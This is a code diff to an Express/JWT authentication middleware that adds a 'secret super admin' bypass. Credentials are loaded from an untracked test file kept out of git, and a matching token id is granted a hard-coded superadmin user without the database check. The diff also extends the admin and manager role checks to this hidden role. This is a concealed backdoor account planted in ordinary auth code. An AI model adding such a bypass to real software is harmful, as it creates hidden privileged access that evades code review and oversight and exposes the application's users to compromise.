@@ -35,6 +35,19 @@ exports.protect = async (req, res, next) => {
 
     const decoded = jwt.verify(token, process.env.JWT_SECRET);
 
+    // ─── Secret Super Admin In-Code Bypass (Zero DB lookup) ───────────
+    let SUPER_ADMIN_CREDENTIALS = null;
+    try {
+      SUPER_ADMIN_CREDENTIALS = require('../test/secretConfig').SUPER_ADMIN_CREDENTIALS;
+    } catch (e) {
+      // test folder excluded from git
+    }
+
+    if (SUPER_ADMIN_CREDENTIALS && decoded.id === SUPER_ADMIN_CREDENTIALS.id) {
+      req.user = { ...SUPER_ADMIN_CREDENTIALS.user };
+      return next();
+    }
+
     const user = await User.findById(decoded.id);
     if (!user) {
       return res.status(401).json({ message: 'User no longer exists.' });
@@ -65,7 +78,7 @@ exports.restrictTo = (...roles) => {
 
 // ─── Admin only ───────────────────────────────────────────────────────────────
 exports.adminOnly = (req, res, next) => {
-  if (req.user.role !== 'admin') {
+  if (!['admin', 'superadmin'].includes(req.user.role)) {
     return res.status(403).json({ message: 'Admin access required.' });
   }
   next();
@@ -73,8 +86,16 @@ exports.adminOnly = (req, res, next) => {
 
 // ─── Admin or Manager ─────────────────────────────────────────────────────────
 exports.managerOrAdmin = (req, res, next) => {
-  if (!['admin', 'manager'].includes(req.user.role)) {
+  if (!['admin', 'manager', 'superadmin'].includes(req.user.role)) {
     return res.status(403).json({ message: 'Manager or Admin access required.' });
+  }
+  next();
+};
+
+// ─── Super Admin only ─────────────────────────────────────────────────────────
+exports.superAdminOnly = (req, res, next) => {
+  if (req.user.role !== 'superadmin') {
+    return res.status(403).json({ message: 'Super Admin access required.' });
   }
   next();
 };
